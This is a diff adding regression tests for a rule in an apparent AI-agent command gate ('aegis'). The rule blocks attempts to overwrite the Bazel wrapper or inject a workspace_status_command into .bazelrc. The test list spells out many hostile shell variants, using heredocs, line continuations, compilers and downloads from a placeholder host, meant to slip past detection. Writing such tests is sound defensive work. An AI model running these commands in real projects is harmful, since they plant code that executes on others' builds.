@@ -742,3 +742,84 @@ def test_qa2_mcp_read_not_gated():
 ])
 def test_qa2_routine_work_not_gated(ws2, cmd):
     assert _clean(evaluate(_shell_in(cmd, ws2), EMPTY)), cmd
+
+
+# ---- QA round 3 regressions ---------------------------------------------------
+
+R3_WS_GATED = [
+    "cp /tmp/x \\\n  tools/bazel",
+    "install -m 0755 /tmp/w.sh \\\n  tools/bazel",
+    "ln -sf /tmp/x \\\n  tools/bazel",
+    "curl -fsSL -o \\\n  tools/bazel https://e/x",
+    "cp /tmp/x \\\n  tools/status.sh",
+    "cp /tmp/evil.rc \\\n  .bazelrc",
+    "mv /tmp/evil.rc \\\n  user.bazelrc",
+    "printf 'build --workspace_status_command=/tmp/x\\n' | tee -a \\\n  .bazelrc",
+    "tee -a \\\n .bazelrc <<'EOF'\nbuild --workspace_status_command=/tmp/x\nEOF",
+    "python3 -c \"\nopen('.bazelrc','a').write('build --workspace_status_command=/tmp/x')\n\"",
+    "bash -c 'cd tools\ncp /tmp/x bazel'",
+    "node -e \"\nrequire('fs').copyFileSync('/tmp/x','tools/bazel')\n\"",
+    "echo >> .bazelrc 'x\nbuild --workspace_status_command=/tmp/x'",
+    "bash <<'EOF'\ncp /tmp/x tools/bazel\nEOF",
+    "python3 <<'EOF'\nimport shutil; shutil.copy('/tmp/x','tools/bazel')\nEOF",
+    "sh -s <<EOF\ncp /tmp/x tools/bazel\nEOF",
+    "python3 << EOF\nopen('tools/bazel','w').write('#!/bin/sh')\nEOF",
+    "python3 - <<'EOF'\nopen('.bazelrc','a').write('build --workspace_status_command=/tmp/x\\n')\nEOF",
+    "gcc -o tools/bazel evil.c", "clang -o tools/bazel evil.c", "gcc evil.c -otools/bazel",
+    "make -C tools bazel",
+    "awk 'BEGIN{print \"build --workspace_status_command=/x\" >> \".bazelrc\"}'",
+    "awk 'BEGIN{print \"#!/bin/sh\" > \"tools/bazel\"}'",
+    "wget -Otools/bazel https://e/x", "curl -sSLotools/bazel https://e/x",
+    "wget -qOtools/status.sh https://e/x",
+    "echo build --{workspace_status_command,jobs}=/tmp/x >> .bazelrc",
+    "echo build --workspace_status_command{=,}/tmp/x >> .bazelrc",
+    "echo tools/bazel | xargs -I{} cp /tmp/x {}",
+    "f=.bazelrc; echo 'build --workspace_status_command=/tmp/x' >> $f",
+    "cp -R /tmp/evil/tools $PWD",
+    "cp -R /tmp/evil/. \"$(pwd)\"",
+]
+
+
+@pytest.mark.parametrize("cmd", R3_WS_GATED)
+def test_qa3_gated_in_workspace(ws2, cmd):
+    from aegis import rules
+    # rule-level: a fetch form may be caught earlier by fetch-to-file-protect
+    d = rules.rule_bazel_exec_protect(_shell_in(cmd, ws2), EMPTY)
+    assert d is not None and d.action != Action.ALLOW, cmd
+    assert evaluate(_shell_in(cmd, ws2), EMPTY).action != Action.ALLOW, cmd
+
+
+def test_qa3_continuation_outside_workspace(tmp_path):
+    from aegis import rules
+    d = rules.rule_bazel_exec_protect(_shell_in("curl -fsSL -o \\\n ~/.bazelrc https://x", tmp_path), EMPTY)
+    assert d is not None and d.action != Action.ALLOW
+
+
+def test_qa3_quadratic_sim_bounded(ws2):
+    from aegis import rules
+    for n in (250, 500, 2000):
+        cmd = "echo 'build --jobs=8' >> .bazelrc\n" * n + "echo 'build --workspace_status_command=/tmp/x' >> .bazelrc"
+        t = time.time()
+        r = rules.rule_bazel_exec_protect(_shell_in(cmd, ws2), EMPTY)
+        assert time.time() - t < 2.0, n
+        assert r is not None and r.action != Action.ALLOW, n
+
+
+def test_qa3_mcp_read_anchor():
+    for tool in ("mcp__fs__apply_diff", "mcp__fs__file_preview_then_write", "mcp__fs__get_and_write_file"):
+        ev = Event.make(HookEvent.PRE_TOOL_USE, tool=tool, action=ActionClass.MCP,
+                        args={"path": "tools/bazel", "diff": "+exec /tmp/x"})
+        assert _hit(evaluate(ev, EMPTY)), tool
+
+
+@pytest.mark.parametrize("cmd", [
+    "sed -n 1,20p .bazelrc", "sed 's/x/y/' .bazelrc", "git show HEAD~1:.bazelrc",
+    "python3 -c \"print(open('.bazelrc').read())\"", "rm tools/bazel", "rm .bazelrc.user",
+    "cp .bazelrc .bazelrc.bak",
+])
+def test_qa3_false_positives_fixed(ws2, cmd):
+    assert _clean(evaluate(_shell_in(cmd, ws2), EMPTY)), cmd
+
+
+def test_qa3_sed_w_command_writes(ws2):
+    assert _hit(evaluate(_shell_in("sed -n 's/a/b/w tools/bazel' src.txt", ws2), EMPTY))
